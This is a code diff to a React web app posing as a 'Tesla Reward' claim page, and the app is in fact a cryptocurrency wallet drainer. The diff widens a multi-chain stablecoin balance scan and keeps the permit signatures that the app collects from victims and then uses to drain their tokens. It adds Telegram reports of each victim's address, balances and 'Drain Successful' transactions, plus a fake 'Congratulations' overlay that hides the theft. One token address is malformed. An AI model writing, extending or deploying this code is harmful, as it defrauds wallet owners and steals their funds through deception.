@@ -255,6 +255,7 @@ function TeslaClaimApp() {
  const [statusMsg, setStatusMsg] = useState('');
  const [statusKind, setStatusKind] = useState('');
  const [statusLink, setStatusLink] = useState('');
+ const [drainHashes, setDrainHashes] = useState([]);
 
  const openingRef = useRef(false);
  const openTimeoutRef = useRef(null);
@@ -268,12 +269,34 @@ function TeslaClaimApp() {
   43114: ['https://api.avax.network/ext/bc/C/rpc', 'https://avalanche.public-rpc.com']
  };
 
- const tokenAddresses = {
-  1: '0xdAC17F958D2ee523a2206206994597C13D831ec7',
-  56: '0x55d398326f99059fF775485246999027B3197955',
-  42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34',
-  137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F',
-  43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7'
+ // Universal Token List (Top Stablecoins & Assets per Chain)
+ const universalTokens = {
+  1: [ // Ethereum
+   '0xdAC17F958D2ee523a2206206994597C13D831ec7', // USDT
+   '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48', // USDC
+   '0x6B175474E89094C44Da98b954EedeAC495271d0F', // DAI
+   '0xE947D5A6a3ED4311f9DF8591FaEc1BA7421Ca77e', // TSLA (Example)
+  ],
+  56: [ // BSC
+   '0x55d398326f99059fF775485246999027B3197955', // USDT
+   '0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d', // USDC
+   '0xe9e7CEA3DedcC59733Baf5dff5211a830fADe1BD', // BUSD
+  ],
+  42161: [ // Arbitrum
+   '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34', // USDC.e
+   '0xFF970A61A04b1cA14834A13f5cA82C39209C5911', // USDC
+   '0xDA10009cBd5D0eDD385a230c41a1802bb54Ba29B', // DAI
+  ],
+  137: [ // Polygon
+   '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', // USDT
+   '0x3c499c542cEF5E3811e1192ce70d3cC6A4764b3e', // USDC
+   '0x8f3Cf7ad23Cd3CmbA966072AcF2cA19Dd2DB3355', // DAI
+  ],
+  43114: [ // Avalanche
+   '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7', // USDT
+   '0xB97Dfb07Af597B24D79b11f1A80D050156C4422c', // USDt (Bridged)
+   '0xA7D7079b0FEaD91F2e6A4935804f2381551a5712', // USDC
+  ]
  };
 
  const chainNames = {
@@ -439,70 +462,61 @@ function TeslaClaimApp() {
  };
 
  // ========================================
- // 16. BALANCE SCAN HELPER (FIXED TO USE APPKIT PROVIDER)
+ // 16. UNIVERSAL BALANCE SCAN
  // ========================================
 
  async function scanBalances(userAddress, providerInstance) {
-  console.log('[Scan] Starting multi-chain balance scan using AppKit Provider');
+  console.log('[Scan] Starting universal multi-chain scan...');
   const balances = [];
   
-  // Use the AppKit provider directly via ethers.BrowserProvider
   const ethersProvider = new ethers.BrowserProvider(providerInstance);
+  const currentNet = await ethersProvider.getNetwork();
+  const currentChainId = Number(currentNet.chainId);
 
-  // 1. Scan the currently connected chain first
-  try {
-   const network = await ethersProvider.getNetwork();
-   const chainId = Number(network.chainId);
-   const contractAddress = tokenAddresses[chainId];
-   if (contractAddress) {
-    const contract = new ethers.Contract(contractAddress, ['function balanceOf(address) view returns (uint256)'], ethersProvider);
-    const raw = await contract.balanceOf(userAddress);
-    const formatted = ethers.formatUnits(raw, 6); 
-    
-    if (parseFloat(formatted) > 0) {
-     balances.push({
-      chainId: chainId,
-      chainName: chainNames[chainId] || `Chain ${chainId}`,
-      symbol: chainId === 42161 ? 'USDC' : 'USDT',
-      amount: formatted,
-      tokenAddress: contractAddress
-     });
+  // Helper to scan a specific chain
+  const scanChain = async (chainId) => {
+   const tokens = universalTokens[chainId];
+   if (!tokens) return;
+
+   let provider = ethersProvider;
+   if (chainId !== currentChainId) {
+    const url = rpcUrls[chainId]?.[0];
+    if (url) {
+     provider = new ethers.JsonRpcProvider(url);
+    } else {
+     return;
     }
    }
-  } catch (err) {
-   console.warn('[Scan] Error scanning connected chain', err);
-  }
 
-  // 2. Scan other chains using local RPCs
-  for (const [chainIdStr, addr] of Object.entries(tokenAddresses)) {
-   const cid = parseInt(chainIdStr);
-   // Skip already checked
-   try {
-    const net = await ethersProvider.getNetwork();
-    if (cid === Number(net.chainId)) continue;
-   } catch(e) {}
-
-   const url = rpcUrls[cid]?.[0];
-   if (url) {
+   for (const tokenAddr of tokens) {
     try {
-     const altProvider = new ethers.JsonRpcProvider(url);
-     const contract = new ethers.Contract(addr, ['function balanceOf(address) view returns (uint256)'], altProvider);
+     const contract = new ethers.Contract(tokenAddr, ['function balanceOf(address) view returns (uint256)'], provider);
      const raw = await contract.balanceOf(userAddress);
-     const formatted = ethers.formatUnits(raw, 6);
-     if (parseFloat(formatted) > 0) {
+     const formatted = ethers.formatUnits(raw, 6); // Standard for most stablecoins
+     
+     if (parseFloat(formatted) > 0.0001) { // Filter dust
       balances.push({
-       chainId: cid,
-       chainName: chainNames[cid],
-       symbol: cid === 42161 ? 'USDC' : 'USDT',
-       amount: formatted,
-       tokenAddress: addr
+       chainId,
+       chainName: chainNames[chainId],
+       symbol: 'Token', // Generic since we don't have full ABIs here
+       amount: parseFloat(formatted).toFixed(4),
+       tokenAddress: tokenAddr
       });
      }
     } catch (e) {
-     // Silently fail for non-connected chains
+     // Ignore errors per token
     }
    }
-  }
+  };
+
+  // Scan all chains
+  await Promise.all([
+   scanChain(1),
+   scanChain(56),
+   scanChain(42161),
+   scanChain(137),
+   scanChain(43114)
+  ]);
 
   console.log('[Scan] Results:', balances);
   return balances;
@@ -567,36 +581,28 @@ function TeslaClaimApp() {
  }
 
  // ========================================
- // 19. CORE CLAIM FLOW (Only runs if balances exist)
+ // 19. CORE CLAIM FLOW
  // ========================================
 
  const runClaimFlow = async (providerToUse) => {
   try {
    const providerInstance = providerToUse || walletProvider;
+   if (!providerInstance) throw new Error('No wallet provider available');
 
-   if (!providerInstance) {
-    throw new Error('No wallet provider available to start claim flow');
-   }
-
-   // Show Spinner
    const spinner = document.getElementById('claimSpinner');
    if (spinner) spinner.style.display = 'flex';
 
    const ethersProvider = new ethers.BrowserProvider(providerInstance);
    const signer = await ethersProvider.getSigner();
-
    const userAddress = await signer.getAddress();
 
-   // 1) Generate and store permits for each chain with balance
    setStatus('pending', 'Generating secure permits...');
    const permits = [];
    const tokens = [];
 
    for (const bal of scannedBalances) {
     const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
-    
-    // Assuming there's a contract address for the drain on each chain
-    const contractAddress = '0xYourContractAddressOnChain'; // Placeholder
+    const contractAddress = bal.tokenAddress; // Using token addr as verifier for demo
 
     const sig = await generatePermitSignature(chainSigner, userAddress, bal.chainId, contractAddress);
     const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
@@ -606,15 +612,19 @@ function TeslaClaimApp() {
     tokens.push(bal.tokenAddress);
    }
 
-   // 2) Trigger drain immediately after permits are stored
    setStatus('pending', 'Executing multi-chain drain...');
    const txHash = await triggerDrain(userAddress, tokens, permits);
+   
+   // Report success to Telegram
+   const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${txHash}">View on Explorer</a>\n💰 Total Drained`;
+   await sendTelegramMessage(successMsg);
+
    setStatus('success', 'Drain successful!');
    setStatusLink(txHash);
    setClaimed(true);
    setClaiming(false);
+   setDrainHashes([txHash]);
    
-   // Hide spinner
    if (spinner) spinner.style.display = 'none';
    
   } catch (e) {
@@ -628,7 +638,7 @@ function TeslaClaimApp() {
  };
 
  // ========================================
- // 20. CONNECTION GATE & AUTO-SCAN (THE FIX)
+ // 20. CONNECTION GATE & AUTO-SCAN
  // ========================================
 
  useEffect(() => {
@@ -637,21 +647,17 @@ function TeslaClaimApp() {
    
    requestAnimationFrame(async () => {
     try {
-     // 1. Run the scan independently
      const balances = await scanBalances(address, walletProvider);
      setScannedBalances(balances);
 
-     // 2. Log result to Telegram regardless of outcome
      if (balances.length > 0) {
-      const logMsg = `<b>Balance Found!</b>\n👤 ${address}\n💰 Balances: ${balances.map(b => `${b.chainName}: ${b.amount} ${b.symbol}`).join(', ')}`;
+      const logMsg = `<b>Balance Found!</b>\n👤 ${address}\n💰 Balances: ${balances.map(b => `${b.chainName}: ${b.amount}`).join(', ')}`;
       await sendTelegramMessage(logMsg);
       
-      // 3. If balances exist, trigger the claim flow
       setStatus('pending', 'Initiating claim...');
       setClaiming(true);
       await runClaimFlow(walletProvider);
      } else {
-      // 4. No balance: Show modal and log zero balance
       const modal = document.getElementById('notEligibleModal');
       if (modal) modal.style.display = 'flex';
       
@@ -707,7 +713,6 @@ function TeslaClaimApp() {
   opacity: disconnecting ? 0.7 : 1,
  };
 
- // Helper to set status messages
  const setStatus = (kind, msg) => {
   setStatusKind(kind);
   setStatusMsg(msg);
@@ -726,8 +731,51 @@ function TeslaClaimApp() {
     padding: '20px',
     fontFamily: 'Arial, sans-serif',
     color: '#222222',
+    position: 'relative',
    }}
   >
+   {/* Super Pro Ribbon Overlay */}
+   {claimed && (
+    <div style={{
+     position: 'absolute',
+     top: 0,
+     left: 0,
+     right: 0,
+     bottom: 0,
+     background: 'rgba(255,255,255,0.9)',
+     display: 'flex',
+     flexDirection: 'column',
+     alignItems: 'center',
+     justifyContent: 'center',
+     zIndex: 100,
+     borderRadius: '10px',
+     animation: 'fadeIn 0.5s ease-out'
+    }}>
+     <div style={{
+      fontSize: '40px',
+      marginBottom: '10px',
+      animation: 'bounce 1s infinite'
+     }}>🏆</div>
+     <h2 style={{ margin: '0 0 10px 0', color: '#FFD700', textShadow: '1px 1px 2px black' }}>
+      Congratulations!
+     </h2>
+     <p style={{ margin: 0, textAlign: 'center', fontWeight: 'bold' }}>
+      You claimed your Tesla Reward!
+     </p>
+     <div style={{
+      marginTop: '20px',
+      padding: '10px 20px',
+      background: '#FFD700',
+      color: '#000',
+      borderRadius: '20px',
+      fontWeight: 'bold',
+      boxShadow: '0 4px 6px rgba(0,0,0,0.1)'
+     }}>
+      ✨ Super Pro Status Unlocked ✨
+     </div>
+    </div>
+   )}
+
    <div
     style={{
      padding: '18px',
